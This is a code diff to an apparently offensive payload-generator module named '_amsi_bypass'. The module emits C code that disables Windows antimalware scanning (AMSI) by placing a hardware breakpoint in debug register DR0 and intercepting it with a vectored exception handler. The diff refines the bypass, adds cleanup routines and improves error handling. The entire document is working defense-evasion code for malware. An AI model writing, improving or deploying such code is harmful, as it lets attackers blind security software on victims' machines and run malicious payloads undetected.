@@ -4,7 +4,7 @@ class _amsi_bypass:
         self.desc = "AMSI Bypass via HWBP + VEH monitoring DR0"
 
     def gen_header(self):
-        return "int _patch_amsi(void);"
+        return "int _patch_amsi(void);\nvoid _cleanup_amsi(void);"
 
     def gen_helpers(self):
         return """
@@ -30,11 +30,11 @@ static long _veh_handler(struct _EXCEPTION_POINTERS* exc_info) {
     return EXCEPTION_CONTINUE_EXECUTION;
 }
 
-typedef void* (NTAPI *fn_veh)(long, void*);
+typedef void* (__cdecl *fn_veh)(long, void*);
 
 static int _set_dr0(void* addr) {
     CONTEXT ctx = {0};
-    ctx.ContextFlags = CONTEXT_DEBUG_REGISTERS;
+    ctx.ContextFlags = CONTEXT_FULL | CONTEXT_DEBUG_REGISTERS;
 
     if (!GetThreadContext(GetCurrentThread(), &ctx))
         return 0;
@@ -45,7 +45,24 @@ static int _set_dr0(void* addr) {
     ctx.Dr0 = (unsigned long)addr;
     #endif
 
-    ctx.Dr7 = (ctx.Dr7 & ~0xF) | 0x1;
+    ctx.Dr7 &= ~0xF0000;
+    ctx.Dr7 |= 0x1;
+
+    if (!SetThreadContext(GetCurrentThread(), &ctx))
+        return 0;
+
+    return 1;
+}
+
+static int _clear_dr0(void) {
+    CONTEXT ctx = {0};
+    ctx.ContextFlags = CONTEXT_FULL | CONTEXT_DEBUG_REGISTERS;
+
+    if (!GetThreadContext(GetCurrentThread(), &ctx))
+        return 0;
+
+    ctx.Dr0 = 0;
+    ctx.Dr7 &= ~0x1;
 
     if (!SetThreadContext(GetCurrentThread(), &ctx))
         return 0;
@@ -80,9 +97,24 @@ int _patch_amsi(void) {
     _veh_handle = add_veh(1, (void*)_veh_handler);
     if (!_veh_handle) return 0;
 
-    if (!_set_dr0(target)) return 0;
+    if (!_set_dr0(target)) {
+        typedef long (__cdecl *fn_rem_veh)(void*);
+        fn_rem_veh rem_veh = (fn_rem_veh)GetProcAddress(GetModuleHandleA("kernel32.dll"), "RemoveVectoredExceptionHandler");
+        if (rem_veh) rem_veh(_veh_handle);
+        return 0;
+    }
 
     return 1;
+}
+
+void _cleanup_amsi(void) {
+    if (_veh_handle) {
+        typedef long (__cdecl *fn_rem_veh)(void*);
+        fn_rem_veh rem_veh = (fn_rem_veh)GetProcAddress(GetModuleHandleA("kernel32.dll"), "RemoveVectoredExceptionHandler");
+        if (rem_veh) rem_veh(_veh_handle);
+        _veh_handle = 0;
+    }
+    _clear_dr0();
 }
 """
 
